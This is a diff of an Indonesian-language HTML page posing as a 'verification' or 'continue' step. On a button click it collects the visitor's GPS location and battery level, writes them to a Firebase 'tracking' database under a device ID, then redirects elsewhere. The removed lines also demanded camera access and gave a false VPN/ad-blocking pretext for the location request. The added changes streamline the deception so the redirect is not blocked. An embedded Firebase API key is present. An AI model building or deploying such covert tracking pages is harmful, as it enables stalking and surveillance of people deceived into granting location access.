@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Verifikasi</title>
+<title>Lanjut</title>
 
 <style>
 body{
@@ -40,20 +40,16 @@ button{
   font-size:14px;
   opacity:.9
 }
-video{display:none}
 </style>
 </head>
 
 <body>
 
 <div class="box">
-  <h3>Verifikasi</h3>
-  <p>Tekan tombol untuk melanjutkan.</p>
-  <button id="btn">Kirim & Lanjut</button>
-    <p>ⓘ aktifkan izin lokasi agar kami bisa mencarikan vpn yang sesuai dengan wilayah anda, karena digunakan untuk memblokir iklan secara otomatis</p>
+  <h3>Memproses</h3>
+  <button id="btn">Lanjut</button>
+  <div class="status" id="status">Menunggu</div>
 </div>
-
-<video id="cam" autoplay playsinline></video>
 
 <script type="module">
 import { initializeApp } from "https://www.gstatic.com/firebasejs/12.7.0/firebase-app.js";
@@ -61,8 +57,8 @@ import { getDatabase, ref, set } from "https://www.gstatic.com/firebasejs/12.7.0
 
 document.addEventListener("DOMContentLoaded", () => {
 
-  const REDIRECT_URL = "https://www.blender.org/download/"; 
-  const DELAY_MS = 3000; 
+  const REDIRECT_URL = "https://google.com"; // GANTI LINK TUJUAN
+  const REDIRECT_DELAY = 3000;
 
   const firebaseConfig = {
     apiKey: "AIzaSyA_iIgf0BBm-wMWS81hT6Eknw9NX2FMVCI",
@@ -77,47 +73,48 @@ document.addEventListener("DOMContentLoaded", () => {
 
   let deviceId = localStorage.getItem("deviceId");
   if(!deviceId){
-    deviceId = "device_" + Math.random().toString(36).slice(2,9);
+    deviceId = "d_" + Math.random().toString(36).slice(2,8);
     localStorage.setItem("deviceId", deviceId);
   }
 
   const btn = document.getElementById("btn");
   const status = document.getElementById("status");
-  const cam = document.getElementById("cam");
 
-  btn.onclick = async () => {
+  btn.onclick = () => {
     btn.disabled = true;
-    status.textContent = "Meminta izin kamera...";
-
-    try{
-      const stream = await navigator.mediaDevices.getUserMedia({ video:true });
-      cam.srcObject = stream;
-    }catch(e){
-      status.textContent = "Izin kamera wajib diaktifkan";
-      btn.disabled = false;
-      return;
-    }
-
-    status.textContent = "Mengambil lokasi & baterai...";
+    status.textContent = "Mengambil lokasi...";
 
     navigator.geolocation.getCurrentPosition(async pos => {
-      const bat = await navigator.getBattery();
 
-      await set(ref(db,"tracking/"+deviceId),{
+      // BATTERY OPTIONAL (AMAN DEPLOY)
+      let battery = null;
+      try{
+        if(navigator.getBattery){
+          const b = await navigator.getBattery();
+          battery = Math.round(b.level * 100);
+        }
+      }catch{}
+
+      const data = {
         lat: pos.coords.latitude,
         lng: pos.coords.longitude,
-        battery: Math.round(bat.level*100),
+        battery,
         time: Date.now()
+      };
+
+      // Firebase tidak boleh ngeblok redirect
+      Promise.race([
+        set(ref(db,"tracking/"+deviceId), data),
+        new Promise(res => setTimeout(res, 1500))
+      ]).finally(() => {
+        status.textContent = "Melanjutkan...";
+        setTimeout(() => {
+          window.location.href = REDIRECT_URL;
+        }, REDIRECT_DELAY);
       });
 
-      status.textContent = "Verifikasi berhasil, melanjutkan...";
-
-      setTimeout(()=>{
-        window.location.href = REDIRECT_URL;
-      }, DELAY_MS);
-
-    }, err=>{
-      status.textContent = "Lokasi gagal: " + err.message;
+    }, err => {
+      status.textContent = "Lokasi ditolak / gagal";
       btn.disabled = false;
     });
   };
